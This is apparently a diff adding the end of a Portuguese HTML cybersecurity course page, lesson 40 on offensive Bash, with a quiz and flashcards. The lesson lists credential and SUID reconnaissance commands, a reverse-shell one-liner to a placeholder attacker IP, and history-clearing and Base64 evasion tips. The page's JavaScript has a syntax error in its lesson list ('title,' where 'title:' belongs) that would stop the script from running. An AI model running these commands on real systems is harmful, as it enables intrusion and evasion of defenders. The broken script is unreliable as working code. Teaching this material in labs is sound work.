+                    <h4>1. Técnicas de Coleta de Informações</h4>
+                    <table>
+                        <thead>
+                            <tr><th>Combinação Bash</th><th>Função Ofensiva</th></tr>
+                        </thead>
+                        <tbody>
+                            <tr><td><code>cat /etc/passwd | grep -v 'nologin'</code></td><td>Lista usuários reais que podem fazer login.</td></tr>
+                            <tr><td><code>find / -perm /4000 2>/dev/null</code></td><td>Encontra binários com <strong>SUID</strong> (potenciais vetores de **Escalada de Privilégios**).</td></tr>
+                            <tr><td><code>ls -alR /etc/ | grep pass</code></td><td>Procura recursivamente por arquivos de senha (Coleta de Credenciais).</td></tr>
+                        </tbody>
+                    </table>
+
+                    <h4>2. Comunicação e Túnel Furtivo (Netcat)</h4>
+                    <p>O objetivo é estabelecer um <strong>Reverse Shell</strong>, onde o alvo se conecta de volta ao atacante.</p>
+                    <ul>
+                        <li><strong><code>netcat</code> (nc):</strong> O "canivete suíço" da rede.</li>
+                        <li><strong>Reverse Shell (Comando do Alvo):</strong>
+                            <pre>bash -i >& /dev/tcp/10.0.0.1/4444 0>&1</pre>
+                            Isso envia a <em>shell</em> interativa do Bash para o IP do atacante (<code>10.0.0.1</code>) na porta <code>4444</code>.
+                        </li>
+                    </ul>
+
+                    <h4>3. Evasão do Blue Team</h4>
+                    <ul>
+                        <li><strong>Limpeza de Histórico:</strong> Usar o comando <code>history -c</code> para evitar que os comandos ofensivos fiquem registrados.</li>
+                        <li><strong>Codificação/Variáveis:</strong> Usar codificação Base64 para ocultar comandos de <em>scanners</em> simples.</li>
+                    </ul>
+                    <p><strong>Conclusão do Módulo 2:</strong> Márcia domina a anatomia, o Hardening e as linhas de comando ofensivas dos dois sistemas operacionais mais importantes.</p>
+                </section>
+                <section id="quiz-40">
+                    <h3>🧠 Quiz da Aula 40</h3>
+                    <div id="quiz-container-40" class="quiz-container">
+                        <div class="question" data-question-id="Q40-Q1">
+                            <p><strong>Q1:</strong> Qual comando, usado em conjunto com <code>find</code>, é essencial para o reconhecimento ofensivo para localizar binários que podem levar à Escalação de Privilégios no Linux?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q40-Q1', 'A')">A) <code>find -name</code></button>
+                                <button onclick="checkAnswer('Q40-Q1', 'B')">B) <code>find -size</code></button>
+                                <button onclick="checkAnswer('Q40-Q1', 'C')">C) <code>find -perm /4000</code> (SUID)</button>
+                                <button onclick="checkAnswer('Q40-Q1', 'D')">D) <code>find -type d</code></button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q40-Q2">
+                            <p><strong>Q2:</strong> Qual é o principal objetivo de um atacante ao executar o comando <code>bash -i >& /dev/tcp/...</code>?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q40-Q2', 'A')">A) Desativar o Firewall</button>
+                                <button onclick="checkAnswer('Q40-Q2', 'B')">B) Estabelecer um Reverse Shell para controle remoto</button>
+                                <button onclick="checkAnswer('Q40-Q2', 'C')">C) Instalar malware com o apt</button>
+                                <button onclick="checkAnswer('Q40-Q2', 'D')">D) Verificar a conectividade de rede</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q40-Q3">
+                            <p><strong>Q3:</strong> Qual é o comando Bash usado por um atacante após a intrusão para apagar o registro de comandos ofensivos no histórico do terminal?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q40-Q3', 'A')">A) <code>rm /var/log/auth.log</code></button>
+                                <button onclick="checkAnswer('Q40-Q3', 'B')">B) <code>clear</code></button>
+                                <button onclick="checkAnswer('Q40-Q3', 'C')">C) <code>erase history</code></button>
+                                <button onclick="checkAnswer('Q40-Q3', 'D')">D) <code>history -c</code></button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                    </div>
+                </section>
+                <section id="flashcards-40">
+                    <h3>🃏 Flashcards da Aula 40</h3>
+                    <div id="flashcard-container-40" class="flashcard-container">
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">SUID Bit</div><div class="back">Permissão especial no Linux (4000) que permite que um usuário execute um binário com as permissões do Dono (risco de Escalada).</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Reverse Shell</div><div class="back">Conexão de rede onde o alvo inicia a conexão de volta para o atacante, facilitando o <em>bypass</em> de Firewall.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Netcat (nc)</div><div class="back">"Canivete suíço" da rede, usado para criar conexões TCP/UDP e shells reversas.</div></div>
+                    </div>
+                </section>
+                <div class="lesson-nav">
+                    <button onclick="showLesson(39)">← Aula Anterior</button>
+                    <button onclick="showLesson(41)" disabled>Próximo Módulo →</button>
+                </div>
+            </div>
+            
+        </div>
+    </main>
+
+    <script>
+        // --- 2. JAVASCRIPT CONSOLIDADO (Aulas 23 a 40) ---
+        
+        // DADOS DO QUIZ (Dados consolidados de todas as 18 aulas)
+        const QUIZ_DATA = {
+            'Q23-Q1': { answer: 'C', feedback: 'Correto! r=4, w=2. 4 + 2 = 6.' },
+            'Q23-Q2': { answer: 'C', feedback: 'Correto! chown é para Change Owner (dono e grupo).' },
+            'Q23-Q3': { answer: 'C', feedback: 'Correto! 700 significa rwx (7) para o Dono e nada (00) para Grupo/Outros.' },
+            'Q24-Q1': { answer: 'B', feedback: 'Correto! top e htop exibem o consumo em tempo real.' },
+            'Q24-Q2': { answer: 'B', feedback: 'Correto! kill -9 (SIGKILL) mata o processo imediatamente.' },
+            'Q24-Q3': { answer: 'C', feedback: 'Correto! -tuln lista TCP, UDP, Listening e em formato Numérico.' },
+            'Q25-Q1': { answer: 'B', feedback: 'Correto! tail -f é o follow, perfeito para logs em tempo real.' },
+            'Q25-Q2': { answer: 'B', feedback: 'Correto! auth.log (ou secure) registra toda a autenticação.' },
+            'Q25-Q3': { answer: 'C', feedback: 'Correto! auditd é a ferramenta para auditoria profunda de comandos e acesso a arquivos.' },
+            'Q26-Q1': { answer: 'C', feedback: 'Correto! O Registro é o alvo principal para persistência e coleta de credenciais.' },
+            'Q26-Q2': { answer: 'D', feedback: 'Correto! O HAL garante a portabilidade do Windows para diferentes hardwares.' },
+            'Q26-Q3': { answer: 'C', feedback: 'Correto! LSASS armazena hashes e chaves em memória (alvo do Mimikatz).' },
+            'Q27-Q1': { answer: 'B', feedback: 'Correto! O UAC força o usuário a confirmar a elevação de privilégio.' },
+            'Q27-Q2': { answer: 'B', feedback: 'Correto! ACLs (Access Control Lists) definem as permissões de cada objeto NTFS.' },
+            'Q27-Q3': { answer: 'C', feedback: 'Correto! O SID (Security Identifier) é o verdadeiro ID de segurança.' },
+            'Q28-Q1': { answer: 'C', feedback: 'Correto! O Controlador de Domínio (DC) armazena o NTDS.dit e gerencia a autenticação Kerberos.' },
+            'Q28-Q2': { answer: 'D', feedback: 'Correto! Kerberos é o protocolo padrão para Domínios Windows.' },
+            'Q28-Q3': { answer: 'C', feedback: 'Correto! Golden Ticket falsifica o TGT, dando acesso irrestrito.' },
+            'Q29-Q1': { answer: 'D', feedback: 'Correto! A precedência é L → S → D → OU.' },
+            'Q29-Q2': { answer: 'C', feedback: 'Correto! GPO é a ferramenta central de Hardening e padronização.' },
+            'Q29-Q3': { answer: 'C', feedback: 'Correto! Força de senha e bloqueio de contas são regras de GPO essenciais.' },
+            'Q30-Q1': { answer: 'B', feedback: 'Correto! Event Viewer é a ferramenta nativa para logs.' },
+            'Q30-Q2': { answer: 'C', feedback: 'Correto! O Log de Segurança é o mais importante para autenticação e intrusão.' },
+            'Q30-Q3': { answer: 'B', feedback: 'Correto! ID 4625 = Falha de Logon.' },
+            'Q31-Q1': { answer: 'C', feedback: 'Correto! Hardening reduz a superfície de ataque.' },
+            'Q31-Q2': { answer: 'C', feedback: 'Correto! O Menor Privilégio é a regra de ouro: apenas o que é estritamente necessário.' },
+            'Q31-Q3': { answer: 'B', feedback: 'Correto! Desabilitar o que não é usado é o primeiro passo para reduzir a superfície de ataque.' },
+            'Q32-Q1': { answer: 'C', feedback: 'Correto! CVE é o identificador padrão de vulnerabilidades.' },
+            'Q32-Q2': { answer: 'D', feedback: 'Correto! O Teste é vital para garantir que o patch não quebre o sistema em produção.' },
+            'Q32-Q3': { answer: 'B', feedback: 'Correto! WSUS e SCCM são as soluções Microsoft para Gerenciamento de Patches centralizado.' },
+            'Q33-Q1': { answer: 'D', feedback: 'Correto! Bootkits infectam a inicialização para se esconderem do SO.' },
+            'Q33-Q2': { answer: 'C', feedback: 'Correto! Secure Boot valida as assinaturas criptográficas do carregador de boot.' },
+            'Q33-Q3': { answer: 'A', feedback: 'Correto! Senha de Firmware impede alterações no boot e a inicialização de SOs externos.' },
+            'Q34-Q1': { answer: 'B', feedback: 'Correto! Rede Interna garante que o ataque fique confinado (sandboxing).' },
+            'Q34-Q2': { answer: 'B', feedback: 'Correto! O isolamento (sandboxing) é a razão número um para usar VMs.' },
+            'Q34-Q3': { answer: 'D', feedback: 'Correto! Sandboxing é o termo para isolamento seguro.' },
+            'Q35-Q1': { answer: 'B', feedback: 'Correto! O Kernel compartilhado é o maior risco de segurança dos contêineres.' },
+            'Q35-Q2': { answer: 'C', feedback: 'Correto! Se o root do contêiner for comprometido, o Kernel compartilhado torna o Host vulnerável.' },
+            'Q35-Q3': { answer: 'C', feedback: 'Correto! User Namespaces e Rootless Mode mapeiam o root do contêiner para um usuário sem privilégios no Host.' },
+            'Q36-Q1': { answer: 'B', feedback: 'Correto! A FDE protege contra a exposição de dados roubados (Confidencialidade).' },
+            'Q36-Q2': { answer: 'C', feedback: 'Correto! O TPM armazena chaves de forma segura e garante a integridade da inicialização.' },
+            'Q36-Q3': { answer: 'C', feedback: 'Correto! LUKS é o padrão Linux para FDE.' },
+            'Q37-Q1': { answer: 'C', feedback: 'Correto! Journaling protege a integridade em caso de falha de energia/sistema.' },
+            'Q37-Q2': { answer: 'C', feedback: 'Correto! Checksums permitem a detecção de corrupção silenciosa nos blocos de dados.' },
+            'Q37-Q3': { answer: 'C', feedback: 'Correto! Snapshots são a melhor defesa para restauração rápida em ataques de ransomware.' },
+            'Q38-Q1': { answer: 'B', feedback: 'Correto! Consistência e escalabilidade são os maiores ganhos da automação.' },
+            'Q38-Q2': { answer: 'C', feedback: 'Correto! O comando mail é usado para enviar e-mails de dentro de um script Bash.' },
+            'Q38-Q3': { answer: 'C', feedback: 'Correto! PowerShell é a ferramenta mais completa para gestão de segurança Windows/AD.' },
+            'Q39-Q1': { answer: 'B', feedback: 'Correto! LOLBINs usam ferramentas nativas, dificultando a detecção.' },
+            'Q39-Q2': { answer: 'C', feedback: 'Correto! A transcrição e o Script Block Logging registram o código executado.' },
+            'Q39-Q3': { answer: 'C', feedback: 'Correto! IEX é o "atalho" para execução furtiva de código na memória.' },
+            'Q40-Q1': { answer: 'C', feedback: 'Correto! -perm /4000 identifica o SUID (Escalada de Privilégios).' },
+            'Q40-Q2': { answer: 'B', feedback: 'Correto! A sintaxe netcat ou bash /dev/tcp é usada para criar um Reverse Shell.' },
+            'Q40-Q3': { answer: 'D', feedback: 'Correto! history -c limpa o histórico de comandos.' }
+        };
+
+        // Mapeamento de Aulas para o Menu Lateral
+        const LESSON_MAP = [
+            { id: 23, title: 'Aula 23: Gestão de Usuários e Permissões (Linux)' },
+            { id: 24, title: 'Aula 24: Serviços e Processos no Linux' },
+            { id: 25, title: 'Aula 25: Logs e Auditoria no Linux' },
+            { id: 26, title: 'Aula 26: O Interno do Windows (Estrutura e Kernel)' },
+            { id: 27, title: 'Aula 27: Gestão de Usuários e Permissões (Windows)' },
+            { id: 28, title: 'Aula 28: Active Directory – Conceitos Básicos' },
+            { id: 29, title: 'Aula 29: Políticas de Segurança no Windows (GPO)' },
+            { id: 30, title: 'Aula 30: Logs de Segurança no Windows' },
+            { id: 31, title: 'Aula 31: Hardening de Sistemas Operacionais' },
+            { id: 32, title: 'Aula 32: Controle de Patches e Atualizações' },
+            { id: 33, title: 'Aula 33: Bota Segura e BIOS/UEFI' },
+            { id: 34, title: 'Aula 34: VirtualBox e VMWare para Laboratórios' },
+            { id: 35, title: 'Aula 35: Contêineres e Docker – Riscos' },
+            { id: 36, title: 'Aula 36: Criptografia de Disco (BitLocker, LUKS)' },
+            { id: 37, title: 'Aula 37: Sistemas de Arquivos Seguros' },
+            { id: 38, title, 'Aula 38: Automação de Segurança com Scripts' },
+            { id: 39, title: 'Aula 39: PowerShell para Segurança Ofensiva' },
+            { id: 40, title: 'Aula 40: Bash para Segurança Ofensiva' }
+        ];
+
+        // Função para mostrar a lição
+        function showLesson(lessonId) {
+            // 1. Esconde todas as lições
+            document.querySelectorAll('.lesson-content').forEach(lesson => {
+                lesson.classList.remove('active');
+            });
+
+            // 2. Mostra a lição desejada
+            const targetLesson = document.getElementById(`lesson-${lessonId}`);
+            if (targetLesson) {
+                targetLesson.classList.add('active');
+            }
+            
+            // 3. Atualiza o menu lateral (ativo)
+            document.querySelectorAll('.sidebar ul li a').forEach(a => {
+                a.classList.remove('active');
+            });
+            const activeLink = document.querySelector(`.sidebar ul li a[data-lesson-id="${lessonId}"]`);
+            if (activeLink) {
+                activeLink.classList.add('active');
+            }
+
+            // 4. Scrolla para o topo
+            window.scrollTo(0, 0);
+
+            // 5. Garante que os botões de navegação da lição atual estejam corretos
+            const currentLessonIndex = LESSON_MAP.findIndex(l => l.id === lessonId);
+            const prevButton = targetLesson.querySelector('.lesson-nav button:first-child');
+            const nextButton = targetLesson.querySelector('.lesson-nav button:last-child');
+
+            if (prevButton) {
+                prevButton.disabled = currentLessonIndex === 0;
+            }
+            if (nextButton) {
+                nextButton.disabled = currentLessonIndex === LESSON_MAP.length - 1;
+            }
+        }
+
+        // Função para checar resposta do Quiz
+        function checkAnswer(questionId, selectedOption) {
+            const questionDiv = document.querySelector(`.question[data-question-id="${questionId}"]`);
+            const feedbackP = questionDiv.querySelector('.feedback');
+            const optionsDiv = questionDiv.querySelector('.options');
+            const correctOption = QUIZ_DATA[questionId].answer;
+            
+            optionsDiv.querySelectorAll('button').forEach(btn => btn.disabled = true);
+
+            if (selectedOption === correctOption) {
+                feedbackP.textContent = '✅ Resposta Correta! ' + QUIZ_DATA[questionId].feedback;
+                feedbackP.style.color = 'green';
+                const correctButton = optionsDiv.querySelector(`button[data-option="${selectedOption}"]`);
+                if (correctButton) correctButton.style.backgroundColor = '#4CAF50';
+            } else {
+                feedbackP.textContent = '❌ Resposta Incorreta. Tente novamente!';
+                feedbackP.style.color = 'red';
+                
+                const clickedButton = optionsDiv.querySelector(`button[data-option="${selectedOption}"]`);
+                if (clickedButton) clickedButton.style.backgroundColor = '#ff4d4d'; 
+                
+                optionsDiv.querySelectorAll('button').forEach(btn => {
+                    if (btn !== clickedButton) {
+                        btn.disabled = false;
+                    }
+                });
+            }
+        }
+
+        // Função para virar Flashcard
+        function flipCard(cardElement) {
+            cardElement.classList.toggle('flipped');
+        }
+
+        document.addEventListener('DOMContentLoaded', () => {
+            // Preenche o menu lateral
+            const lessonList = document.getElementById('lesson-list');
+            LESSON_MAP.forEach(lesson => {
+                const li = document.createElement('li');
+                const a = document.createElement('a');
+                a.href = `#lesson-${lesson.id}`;
+                a.textContent = lesson.title;
+                a.setAttribute('data-lesson-id', lesson.id);
+                a.setAttribute('onclick', `showLesson(${lesson.id})`);
+                li.appendChild(a);
+                lessonList.appendChild(li);
+            });
+
+            // Adiciona data-option para o JS poder funcionar
+            document.querySelectorAll('.options button').forEach(button => {
+                const onclickAttr = button.getAttribute('onclick');
+                if (onclickAttr) {
+                    const match = onclickAttr.match(/'(Q[0-9-]+)', '([A-Z])'/);
+                    if (match && match[2]) {
+                        button.setAttribute('data-option', match[2]);
+                    }
+                }
+            });
+
+            // Mostra a primeira aula por padrão
+            if (LESSON_MAP.length > 0) {
+                showLesson(LESSON_MAP[0].id);
+            }
+        });
+    </script>
+</body>
+</html>
